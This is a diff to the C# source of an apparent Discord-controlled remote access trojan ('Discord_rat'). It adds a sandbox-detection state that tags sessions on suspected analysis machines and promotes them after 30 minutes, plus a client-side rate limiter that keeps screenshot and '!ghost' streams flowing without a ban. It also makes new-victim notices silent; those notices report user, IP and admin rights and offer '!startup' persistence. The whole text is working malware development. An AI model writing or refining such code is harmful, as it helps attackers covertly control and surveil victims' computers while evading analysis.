@@ -451,8 +451,10 @@ namespace Discord_rat
             }
             try
             {
+                await DiscordLimiter.WaitAsync();
                 using (HttpResponseMessage response = await Http.GetAsync("https://discord.com/api/v9/oauth2/applications/@me"))
                 {
+                    DiscordLimiter.Observe(response);
                     response.EnsureSuccessStatusCode();
                     string body = await response.Content.ReadAsStringAsync();
                     Dictionary<object, object> application = JsonToDictionary(body);
@@ -556,39 +558,69 @@ namespace Discord_rat
                 Log("state write failed: " + error.Message);
             }
         }
-        /// <summary>Machine name for this session, computed once for the channel tag and its rename.</summary>
+        /// <summary>Display name for this session, computed once for the channel tag and its rename.</summary>
         private static string sessionDisplayName;
         /// <summary>Session number this process owns, so !exit can rename the same channel back.</summary>
         private static int sessionNumber;
+        /// <summary>Tag the channel carries right now, so the promotion timer knows when to stop.</summary>
+        private static SessionState sessionState = SessionState.Active;
         /// <summary>
-        /// Name shown in the channel tag. The machine name is preferred because it tells an
-        /// operator which host a channel belongs to; a name under five characters or one that
-        /// cleans down to nothing is replaced by the account name.
+        /// The three states a session channel can be in. Active and Inactive are controlled by
+        /// the payload lifecycle; Suspicious is set at creation when the host looks like a fresh
+        /// analysis machine and is promoted to Active by the timer or the next launch.
+        /// </summary>
+        private enum SessionState
+        {
+            Active,
+            Inactive,
+            Suspicious
+        }
+        /// <summary>
+        /// Name shown in the channel tag. The account name is preferred because an operator
+        /// usually knows which person the session belongs to; the machine name is the fallback
+        /// when the account name cleans down to nothing.
         /// </summary>
         private static string SessionDisplayName()
         {
             if (sessionDisplayName != null) return sessionDisplayName;
-            string candidate = (Environment.MachineName ?? string.Empty).Trim();
-            if (candidate.Length < 5) candidate = (Environment.UserName ?? string.Empty).Trim();
-            StringBuilder clean = new StringBuilder(candidate.Length);
-            foreach (char c in candidate)
-            {
-                // Discord rejects spaces and punctuation in channel names; keep the alphanumerics
-                if (char.IsLetterOrDigit(c)) clean.Append(c);
-            }
-            string result = clean.ToString();
+            string result = SanitizeName(Environment.UserName);
+            if (result.Length == 0) result = SanitizeName(Environment.MachineName);
             if (result.Length == 0) result = "host";
             if (result.Length > 24) result = result.Substring(0, 24);
             sessionDisplayName = result;
             return result;
         }
-        /// <summary>
-        /// green circle while the payload is live, hollow circle after !exit. Discord caps
-        /// channel names at 100 characters, so the suffix is trimmed and the tag is kept.
-        /// </summary>
-        private static string FormatSessionChannel(int number, bool active)
+        /// <summary>Keeps the alphanumerics only; Discord rejects spaces and punctuation in names.</summary>
+        private static string SanitizeName(string value)
         {
-            string tag = active ? "\U0001F7E2" : "\u2B55";
+            string candidate = (value ?? string.Empty).Trim();
+            StringBuilder clean = new StringBuilder(candidate.Length);
+            foreach (char c in candidate)
+            {
+                if (char.IsLetterOrDigit(c)) clean.Append(c);
+            }
+            return clean.ToString();
+        }
+        /// <summary>
+        /// Green while the payload is live, yellow while the host looks like a fresh analysis
+        /// machine, hollow after a deliberate exit. Discord caps names at 100 characters, so the
+        /// suffix is trimmed and the tag is kept.
+        /// </summary>
+        private static string FormatSessionChannel(int number, SessionState state)
+        {
+            string tag;
+            switch (state)
+            {
+                case SessionState.Suspicious:
+                    tag = "\U0001F7E1";
+                    break;
+                case SessionState.Inactive:
+                    tag = "\u2B55";
+                    break;
+                default:
+                    tag = "\U0001F7E2";
+                    break;
+            }
             string name = tag + "session-" + number.ToString() + "-" + SessionDisplayName();
             if (name.Length <= 100) return name;
             int cut = 100;
@@ -690,18 +722,39 @@ namespace Discord_rat
                 {
                     sessionNumber = savedNumber;
                 }
-                // a channel left behind by !exit still says offline; this process is alive, so
-                // the tag goes back to green before the operator is told the session is up
-                if (!IsActiveSessionName(existingName))
+                // the tag has to describe this launch, not the last one: a channel left behind
+                // by !exit becomes green, and a channel left yellow by a launch that has since
+                // proved itself is promoted on the spot
+                SessionState current = StateFromName(existingName);
+                bool suspicious = AntiVm.IsSuspiciousEnvironment();
+                SessionState desired = suspicious ? SessionState.Suspicious : SessionState.Active;
+                // the field has to match the tag even when no rename is needed, otherwise the
+                // promotion timer reads the default Active and never fires
+                sessionState = desired;
+                if (current != desired)
                 {
-                    await MarkSessionActive(savedChannel, savedNumber);
+                    if (desired == SessionState.Suspicious)
+                    {
+                        await MarkSessionSuspicious(savedChannel, savedNumber);
+                    }
+                    else
+                    {
+                        await MarkSessionActive(savedChannel, savedNumber);
+                    }
+                }
+                if (desired == SessionState.Suspicious && savedNumber > 0)
+                {
+                    Task promotion = PromoteSuspiciousSession(savedNumber, savedChannel);
+                    Log("promotion timer armed: " + promotion.Id);
                 }
                 Log("reusing session channel " + existingName);
                 return savedChannel;
             }
             string url = string.Format("https://discord.com/api/v9/guilds/{0}/channels", (string)guilds_id);
             sessionNumber = biggest;
-            string channelName = FormatSessionChannel(biggest, true);
+            bool looksSuspicious = AntiVm.IsSuspiciousEnvironment();
+            sessionState = looksSuspicious ? SessionState.Suspicious : SessionState.Active;
+            string channelName = FormatSessionChannel(biggest, sessionState);
             string new_channel_id = await CreateChannel(url, channelName);
             if (new_channel_id == null)
             {
@@ -717,7 +770,13 @@ namespace Discord_rat
             string starting_payload = string.Format(
                 "@everyone \u26D3\uFE0F New session opened session-{0} | User: {1} | IP: {2} | Admin: {3} | Use !startup to add to startup",
                 biggest, Environment.UserName, LocalIPv4(), IsElevated());
-            await Send_message(new_channel_id, starting_payload);
+            await Send_message(new_channel_id, starting_payload, false);
+            if (looksSuspicious)
+            {
+                // armed only after the channel exists and the operator has been told about it
+                Task promotion = PromoteSuspiciousSession(biggest, new_channel_id);
+                Log("promotion timer armed: " + promotion.Id);
+            }
             return new_channel_id;
         }
         /// <summary>
@@ -731,13 +790,17 @@ namespace Discord_rat
                 var payload = new Dictionary<object, object> { { "name", name }, { "type", 0 } };
                 using (StringContent content = new StringContent(DictionaryToJson(payload),
                     Encoding.UTF8, "application/json"))
-                using (HttpResponseMessage result = await Http.PostAsync(url, content))
                 {
-                    string response = await result.Content.ReadAsStringAsync();
-                    if (!result.IsSuccessStatusCode) return null;
-                    var newdict = JsonToDictionary(response);
-                    object id;
-                    return newdict.TryGetValue("id", out id) ? Convert.ToString(id) : null;
+                    await DiscordLimiter.WaitAsync();
+                    using (HttpResponseMessage result = await Http.PostAsync(url, content))
+                    {
+                        DiscordLimiter.Observe(result);
+                        string response = await result.Content.ReadAsStringAsync();
+                        if (!result.IsSuccessStatusCode) return null;
+                        var newdict = JsonToDictionary(response);
+                        object id;
+                        return newdict.TryGetValue("id", out id) ? Convert.ToString(id) : null;
+                    }
                 }
             }
             catch (Exception error)
@@ -750,6 +813,18 @@ namespace Discord_rat
         private static bool IsActiveSessionName(string name)
         {
             return !string.IsNullOrEmpty(name) && name.StartsWith("\U0001F7E2", StringComparison.Ordinal);
+        }
+        /// <summary>True when the name carries the suspicious tag.</summary>
+        private static bool IsSuspiciousSessionName(string name)
+        {
+            return !string.IsNullOrEmpty(name) && name.StartsWith("\U0001F7E1", StringComparison.Ordinal);
+        }
+        /// <summary>Tag a channel name currently carries, inferred from its leading character.</summary>
+        private static SessionState StateFromName(string name)
+        {
+            if (IsSuspiciousSessionName(name)) return SessionState.Suspicious;
+            if (IsActiveSessionName(name)) return SessionState.Active;
+            return SessionState.Inactive;
         }
         /// <summary>
         /// PATCHes the channel name and waits one second for Discord to publish it. The wait is
@@ -768,8 +843,10 @@ namespace Discord_rat
                 {
                     request.Content = new StringContent(DictionaryToJson(payload),
                         Encoding.UTF8, "application/json");
+                    await DiscordLimiter.WaitAsync();
                     using (HttpResponseMessage response = await Http.SendAsync(request))
                     {
+                        DiscordLimiter.Observe(response);
                         // the body is irrelevant; reading it releases the connection
                         await response.Content.ReadAsStringAsync();
                         if (!response.IsSuccessStatusCode)
@@ -794,7 +871,8 @@ namespace Discord_rat
             // gateway connection cannot hold up !exit, !shutdown, !restart or !logoff
             try
             {
-                await RenameSessionChannel(ChannelId, FormatSessionChannel(sessionNumber, false));
+                sessionState = SessionState.Inactive;
+                await RenameSessionChannel(ChannelId, FormatSessionChannel(sessionNumber, SessionState.Inactive));
                 await Task.Delay(1000);
             }
             catch (Exception error)
@@ -811,7 +889,32 @@ namespace Discord_rat
         private static async Task MarkSessionActive(string channelId, int number)
         {
             if (number <= 0) return;
-            await RenameSessionChannel(channelId, FormatSessionChannel(number, true));
+            sessionState = SessionState.Active;
+            await RenameSessionChannel(channelId, FormatSessionChannel(number, SessionState.Active));
+        }
+        /// <summary>
+        /// Marks the channel suspicious. The tag says "this host might be an analysis machine"
+        /// without refusing to run: a false positive costs a colour, not a session.
+        /// </summary>
+        private static async Task MarkSessionSuspicious(string channelId, int number)
+        {
+            if (number <= 0) return;
+            sessionState = SessionState.Suspicious;
+            await RenameSessionChannel(channelId, FormatSessionChannel(number, SessionState.Suspicious));
+        }
+        /// <summary>
+        /// The 30 minute promotion. A payload that survives half an hour on a host is not a
+        /// five-minute sandbox, so the yellow tag is dropped without asking the operator. The
+        /// loop checks the live state first: an !exit or a manual rename cancels the promotion.
+        /// </summary>
+        private static async Task PromoteSuspiciousSession(int number, string channelId)
+        {
+            await Task.Delay(TimeSpan.FromMinutes(30));
+            if (sessionState != SessionState.Suspicious) return;
+            if (sessionNumber != number) return;
+            if (string.IsNullOrEmpty(channelId) || channelId != ChannelId) return;
+            await MarkSessionActive(channelId, number);
+            Log("promoted suspicious session to active");
         }
         public static async Task handler(Dictionary<object, object> data)
         {
@@ -927,10 +1030,20 @@ namespace Discord_rat
 
 
         }
-        public static async Task<bool> Send_message(string channelid, string message)
+        /// <summary>
+        /// Posts one message. <paramref name="allowMentions"/> false adds the allowed_mentions
+        /// object with an empty parse list, so an @everyone in the text renders as text without
+        /// notifying anyone. The connection notice uses that: an operator does not need a push
+        /// notification for every host that comes online.
+        /// </summary>
+        public static async Task<bool> Send_message(string channelid, string message, bool allowMentions = true)
         {
             string url = string.Format("https://discord.com/api/v9/channels/{0}/messages", channelid);
             var payload = new Dictionary<object, object> { { "content", message } };
+            if (!allowMentions)
+            {
+                payload["allowed_mentions"] = new Dictionary<object, object> { { "parse", new object[0] } };
+            }
             string textpayload = DictionaryToJson(payload);
             for (int attempt = 0; attempt < 2; attempt++)
             {
@@ -939,8 +1052,10 @@ namespace Discord_rat
                 {
                     try
                     {
+                        await DiscordLimiter.WaitAsync();
                         using (HttpResponseMessage result = await Http.PostAsync(url, content))
                         {
+                            DiscordLimiter.Observe(result);
                             if ((int)result.StatusCode == 429 && attempt == 0)
                             {
                                 // Discord puts the wait in retry_after, in seconds
@@ -958,7 +1073,8 @@ namespace Discord_rat
                                 {
                                     // body was not the documented shape; the 1 s default stands
                                 }
-                                await Task.Delay(TimeSpan.FromSeconds(Math.Min(wait, 10.0)));
+                                // the documented retry_after, plus the same buffer the header path uses
+                                await Task.Delay(TimeSpan.FromSeconds(Math.Min(wait, 10.0) + 0.5));
                                 continue;
                             }
                             result.EnsureSuccessStatusCode();
@@ -987,13 +1103,22 @@ namespace Discord_rat
             }
             try
             {
-                HttpResponseMessage response = await httpClient.PostAsync(string.Format("https://discord.com/api/v9/channels/{0}/messages", channelid), form);
-                response.EnsureSuccessStatusCode();
+                await DiscordLimiter.WaitAsync();
+                using (HttpResponseMessage response = await httpClient.PostAsync(
+                    string.Format("https://discord.com/api/v9/channels/{0}/messages", channelid), form))
+                {
+                    DiscordLimiter.Observe(response);
+                    response.EnsureSuccessStatusCode();
+                }
                 return true;
             }
             catch
             {
                 return false;
+            }
+            finally
+            {
+                form.Dispose();
             }
         }
         public static byte[] StringToBytes(string input)
@@ -1014,11 +1139,14 @@ namespace Discord_rat
             {
                 try
                 {
-                    using (HttpResponseMessage response = await Http.PostAsync(string.Format("https://discord.com/api/v9/channels/{0}/messages", channelid), form))
+                    await DiscordLimiter.WaitAsync();
+                    using (HttpResponseMessage response = await Http.PostAsync(
+                        string.Format("https://discord.com/api/v9/channels/{0}/messages", channelid), form))
                     {
+                        DiscordLimiter.Observe(response);
                         if ((int)response.StatusCode == 429 && attempt == 0)
                         {
-                            await Task.Delay(1000);
+                            await Task.Delay(1500);
                             continue;
                         }
                         response.EnsureSuccessStatusCode();
@@ -1248,8 +1376,10 @@ namespace Discord_rat
             // connection checked out of the pool until the finalizer runs
             try
             {
+                await DiscordLimiter.WaitAsync();
                 using (HttpResponseMessage response = await Http.DeleteAsync(url))
                 {
+                    DiscordLimiter.Observe(response);
                     await response.Content.ReadAsStringAsync();
                 }
             }
@@ -2345,6 +2475,129 @@ namespace Discord_rat
 
         /// <summary>Shared HTTP client. One instance for the process lifetime; the auth header is set once.</summary>
         public static readonly HttpClient Http = new HttpClient();
+
+        /// <summary>
+        /// Client side rate limiting for one bot token. Discord publishes three headers on every
+        /// REST response: how many requests are left in the current bucket, when the bucket
+        /// resets, and which bucket it was. The limiter reads them and holds every request back
+        /// until the window is clear, so a burst of screenshot frames or a !ghost stream cannot
+        /// walk the token into a 429 ban.
+        ///
+        /// Two limits are enforced: a hard ceiling of 50 requests per rolling second for the
+        /// token, and whatever the last response's X-RateLimit-Remaining said. Both are advisory
+        /// in the protocol, so the limiter treats them as floors, never as permission to go
+        /// faster.
+        /// </summary>
+        internal static class DiscordLimiter
+        {
+            /// <summary>Token-wide ceiling. Discord's documented global is 50 per second.</summary>
+            private const int MaxPerSecond = 50;
+            /// <summary>Padding added to every server supplied wait so the next call lands after the reset.</summary>
+            private const int BufferMs = 500;
+
+            private static readonly object Gate = new object();
+            private static readonly Queue<DateTime> Window = new Queue<DateTime>();
+            private static DateTime resumeAt = DateTime.MinValue;
+
+            /// <summary>
+            /// Blocks until one request may be sent. The rolling window is trimmed on entry, so
+            /// the cost is proportional to the number of calls in the last second, not to the
+            /// process lifetime.
+            /// </summary>
+            public static async Task WaitAsync()
+            {
+                while (true)
+                {
+                    TimeSpan delay;
+                    lock (Gate)
+                    {
+                        DateTime now = DateTime.UtcNow;
+                        while (Window.Count > 0 && (now - Window.Peek()).TotalMilliseconds >= 1000)
+                        {
+                            Window.Dequeue();
+                        }
+                        if (now < resumeAt)
+                        {
+                            delay = resumeAt - now;
+                        }
+                        else if (Window.Count >= MaxPerSecond)
+                        {
+                            double wait = 1000 - (now - Window.Peek()).TotalMilliseconds;
+                            delay = TimeSpan.FromMilliseconds(wait < 1 ? 1 : wait);
+                        }
+                        else
+                        {
+                            Window.Enqueue(now);
+                            return;
+                        }
+                    }
+                    if (delay < TimeSpan.FromMilliseconds(1)) delay = TimeSpan.FromMilliseconds(1);
+                    await Task.Delay(delay);
+                }
+            }
+
+            /// <summary>
+            /// Reads the three rate limit headers and, when the bucket is empty, parks every
+            /// later request until it resets. A response without the headers (an error page, a
+            /// proxy) is simply ignored.
+            /// </summary>
+            public static void Observe(HttpResponseMessage response)
+            {
+                if (response == null) return;
+                try
+                {
+                    int remaining;
+                    if (TryHeader(response, "X-RateLimit-Remaining", out remaining) && remaining > 0)
+                    {
+                        return;
+                    }
+                    double resetAfter;
+                    if (!TryHeader(response, "X-RateLimit-Reset-After", out resetAfter))
+                    {
+                        if ((int)response.StatusCode != 429) return;
+                        resetAfter = 1.0;
+                    }
+                    DateTime until = DateTime.UtcNow.AddMilliseconds(resetAfter * 1000 + BufferMs);
+                    lock (Gate)
+                    {
+                        if (until > resumeAt) resumeAt = until;
+                    }
+                }
+                catch (Exception)
+                {
+                    // a malformed header is not a reason to fail the request
+                }
+            }
+
+            /// <summary>Parses one header as an integer, tolerating quotes and whitespace.</summary>
+            private static bool TryHeader(HttpResponseMessage response, string name, out int value)
+            {
+                value = 0;
+                IEnumerable<string> raw;
+                if (!response.Headers.TryGetValues(name, out raw)) return false;
+                foreach (string entry in raw)
+                {
+                    string text = (entry ?? string.Empty).Trim().Trim('"');
+                    if (int.TryParse(text, out value)) return true;
+                }
+                return false;
+            }
+
+            /// <summary>Parses one header as a double; Reset-After carries fractional seconds.</summary>
+            private static bool TryHeader(HttpResponseMessage response, string name, out double value)
+            {
+                value = 0;
+                IEnumerable<string> raw;
+                if (!response.Headers.TryGetValues(name, out raw)) return false;
+                foreach (string entry in raw)
+                {
+                    string text = (entry ?? string.Empty).Trim().Trim('"');
+                    if (double.TryParse(text, System.Globalization.NumberStyles.Float,
+                        System.Globalization.CultureInfo.InvariantCulture, out value)) return true;
+                }
+                return false;
+            }
+        }
 
         /// <summary>Sets the one header every REST call needs. Called once at startup.</summary>
         public static void InitHttp()
